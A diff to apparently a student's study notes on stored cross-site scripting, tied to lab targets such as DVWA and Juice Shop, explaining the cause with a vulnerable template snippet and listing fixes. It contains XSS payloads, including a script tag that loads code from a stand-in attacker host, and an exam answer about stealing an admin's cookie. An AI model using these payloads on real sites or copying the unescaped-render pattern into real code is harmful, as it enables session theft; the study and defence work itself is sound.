@@ -23,3 +23,20 @@ Stored payloads may be truncated — use short ones (`<svg onload=grant()>`) or 
 `<script src=//YOU/x.js></script>`.
 
 Seen in: `xss2` (bench log, `author`/`text` rendered raw), DVWA "XSS (Stored)", Juice Shop.
+
+## Why it happens
+Same as reflected XSS, but the unencoded input is **saved** (comment, profile, log entry) and shown
+to every visitor later — including admins/bots with privileged cookies.
+```python
+db.save(author=request.form["author"], text=request.form["text"])
+# template: {{ entry.text | safe }}        ← rendered as HTML for everyone
+```
+
+## Fix
+- Encode on output (auto-escaping, no `|safe`); if rich text is needed, sanitize with an allowlist
+  sanitizer (DOMPurify / bleach).
+- CSP, `HttpOnly` session cookies.
+
+**Explain it (exam)**: "Stored XSS (CWE-79): the bench log stores `author`/`text` and renders them raw,
+so our script runs in the admin's browser and sends us their cookie. Fix: output encoding/sanitization,
+CSP, HttpOnly."
